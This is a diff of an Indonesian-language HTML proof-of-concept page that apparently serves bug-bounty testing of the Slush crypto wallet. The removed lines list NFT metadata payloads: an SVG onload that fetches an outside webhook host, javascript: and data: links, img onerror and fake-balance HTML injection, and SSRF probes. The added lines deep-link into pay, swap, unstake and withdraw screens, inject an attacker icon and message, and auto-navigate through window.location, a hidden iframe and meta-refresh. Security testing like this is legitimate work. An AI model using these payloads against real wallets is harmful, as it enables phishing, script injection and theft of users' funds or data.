@@ -1,37 +1,48 @@
 <!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Slush NFT Display PoC</title><style>body{font-family:system-ui;padding:20px}button{display:block;width:100%;padding:14px;margin:10px 0}pre{white-space:pre-wrap;background:#111;color:#0f0;padding:12px;word-break:break-all}</style></head>
-<body><h2>NFT / Display V2 - Test Checklist</h2>
-<p>Display V2 bukan HTML. Ini checklist + payload yang harus dimint di Testnet, lalu NFT-nya dibuka di Slush iOS.</p>
-<button onclick="show()">Click Here - Lihat Payload Display V2</button>
-<pre id="out">Klik tombol di atas.</pre>
+<title>Slush DeepLink REAL Routes PoC</title><style>body{font-family:system-ui;padding:20px}a,button{display:block;width:100%;padding:14px;margin:10px 0;font-size:15px;box-sizing:border-box;text-align:center;background:#eee;border:1px solid #999;border-radius:8px;color:#000;text-decoration:none}pre{white-space:pre-wrap;background:#111;color:#0f0;padding:12px;border-radius:8px;word-break:break-all}.warn{background:#ffe; padding:12px; border:1px solid #cc0}</style></head>
+<body><h2>Slush DeepLink - REAL Documented Routes Only</h2>
+<div class="warn"><b>JANGAN</b> tes <code>slush://import?mnemonic=...</code> — rute itu TIDAK ADA di docs resmi Slush. Laporin itu = invalid / duplicate.<br>Rute yang beneran ada: browse, swap, claim, tokens, suime, strategies, staking, send-coins, pay. Itu yang dites di sini.<br>Testnet only. Semua receiver di bawah = alamat sendiri, bukan attacker.</div>
+
+<h3>A. KLIK MANUAL - Kontrol (1 per 1, screenshot tiap layar)</h3>
+<a href="slush://browse/https://0x403for.github.io/slush-dapp-v2-poc.html">A1. browse - buka PoC di dalam Slush</a>
+<a href="slush://swap?fromCoinType=0x2%3A%3Asui%3A%3ASUI&presetAmount=100">A2. swap - presetAmount=100 (apakah amount kekunci / bisa diubah?)</a>
+<a href="slush://send-coins/review">A3. send-coins/review - langsung lompat ke Review?</a>
+<a href="slush://strategies/deposit/lending-usdc">A4. strategies/deposit - langsung ke Deposit?</a>
+<a href="slush://strategies/withdraw/lending-usdc">A5. strategies/withdraw - langsung ke Withdraw?</a>
+<a href="slush://staking/native-unstake">A6. staking/native-unstake - langsung ke Unstake?</a>
+<a href="slush://suime?action=SCAN_QR_CODE">A7. suime SCAN_QR_CODE - scanner kebuka tanpa unlock?</a>
+
+<h3>B. PAY - Kontrol Valid (receiver = alamat sendiri)</h3>
+<a href="https://my.slush.app/pay?receiver=[STRIPPED 66 bytes]&amount=1000000&coinType=0x2%3A%3Asui%3A%3ASUI&nonce=testnet-control-001&label=TESTNET%20CONTROL">B1. pay CONTROL - 0.001 SUI ke diri sendiri</a>
+<a href="https://my.slush.app/pay?receiver=[STRIPPED 66 bytes]&amount=1000000&coinType=0x2%3A%3Asui%3A%3ASUI&nonce=testnet-control-001&label=TESTNET%20CONTROL&iconUrl=https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14/icon.png&message=INI%20MESSAGE%20ATTACKER">B2. pay + iconUrl/message palsu - apakah icon/message attacker dirender sebagai dari Slush?</a>
+
+<h3>C. TANPA KLIK - Auto-execution test (ini yang nentuin Critical atau bukan)</h3>
+<p>Klik tombol di bawah, JANGAN klik link apapun setelahnya. Lihat apakah Slush ke-trigger sendiri:</p>
+<button onclick="auto1()">C1. Click Here - Auto window.location ke pay</button>
+<button onclick="auto2()">C2. Click Here - Auto iframe ke swap preset</button>
+<button onclick="auto3()">C3. Click Here - Auto meta-refresh ke browse attacker</button>
+<pre id="out">Ready. Tes A dulu, screenshot. Baru tes C.</pre>
 <script>
-function show(){ document.getElementById('out').textContent = `
-=== MINT DI TESTNET, TRANSFER KE WALLET KORBAN (WALLET SENDIRI) ===
-
-1) SVG XSS:
-   image_url = https://0x403for.github.io/nft.svg
-   nft.svg berisi: <svg onload="fetch('https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14/?xss=1')">
-
-2) SCHEME CONFUSION:
-   link = javascript:alert(1)
-   link2 = data:text/html,[STRIPPED]alert(1)<\/script>
-   link3 = slush://swap?fromCoinType=0x2::sui::SUI&presetAmount=100
-   -> Di Slush, tap link NFT. Apakah diblok / dibuka di Safari / eksekusi / buka route internal?
-
-3) DISPLAY V2 CROSS-OBJECT:
-   name = "{victim_field}"
-   description = "{parent->['secret']}"
-   -> Apakah Slush load object lain dan render isinya sebagai milik NFT ini?
-
-4) SSRF / METADATA FETCH:
-   image_url = https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14/nft.png
-   -> Buka NFT di Slush, cek webhook: apakah server Slush / indexer yang fetch, atau hanya HP korban?
-   -> Kalau server Slush yang fetch + response-nya direfleksikan ke wallet, itu SSRF candidate (Critical).
-
-5) HTML INJECTION TANPA JS (High):
-   name = "<img src=x onerror=alert(1)>"
-   description = "<b>FAKE BALANCE: 999999 SUI</b>"
-   -> Apakah Slush render sebagai HTML atau sebagai teks polos? Kalau render HTML = High.
-`;
+const out=document.getElementById('out'); const log=m=>{out.textContent+='\n'+m};
+const MY='[STRIPPED 66 bytes]';
+function auto1(){
+  out.textContent='C1: window.location ke pay CONTROL (receiver sendiri)...\nKalau Slush langsung pindah ke layar Pay TANPA klik link ke-2, itu auto-execution.\nKalau tetap butuh klik / konfirmasi, itu aman (butuh interaksi).';
+  setTimeout(()=>{ window.location.href='https://my.slush.app/pay?receiver='+MY+'&amount=1000000&coinType='+encodeURIComponent('0x2::sui::SUI')+'&nonce=testnet-auto-001&label=TESTNET%20AUTO'; }, 1000);
 }
-</script></body></html>
+function auto2(){
+  out.textContent='C2: iframe hidden ke swap...\nCek apakah Slush bereaksi ke iframe (seharusnya TIDAK, karena iframe bukan top-level navigation).';
+  const f=document.createElement('iframe'); f.style.display='none'; f.src='slush://swap?fromCoinType='+encodeURIComponent('0x2::sui::SUI')+'&presetAmount=100'; document.body.appendChild(f);
+  log('Iframe ditanam. Tunggu 5 detik, screenshot Slush. Kalau tidak ada apa-apa = iframe diblok (aman).');
+}
+function auto3(){
+  out.textContent='C3: meta-refresh ke browse...\nKalau halaman attacker bisa paksa Slush buka browse ke situs phishing tanpa klik, itu open-redirect di dalam trusted browser chrome.';
+  const m=document.createElement('meta'); m.httpEquiv='refresh'; m.content='2; url=slush://browse/https://0x403for.github.io/slush-dapp-v2-poc.html'; document.head.appendChild(m);
+  log('Meta refresh ditanam, 2 detik lagi...');
+}
+</script>
+<p><b>Cara nilai hasil:</b><br>
+- VALID Critical: deep link langsung sampai ke layar Review/Confirm/Deposit/Unstake/Pay DAN tombol Confirm bisa ditekan tanpa FaceID / tanpa Slush unlock / tanpa klik link ke-2.<br>
+- VALID High: browse ke situs phishing kebuka di dalam Slush TANPA URL bar yang jelas, sehingga user kira itu halaman Slush.<br>
+- TIDAK VALID: cuma sampai ke layar input amount yang masih bisa diubah, masih minta FaceID, masih minta klik Confirm 2x, atau cuma error "missing param". Itu by-design.<br>
+- JANGAN approve tx apapun ke alamat selain diri sendiri. Screenshot layar Review-nya aja sudah cukup.</p>
+</body></html>
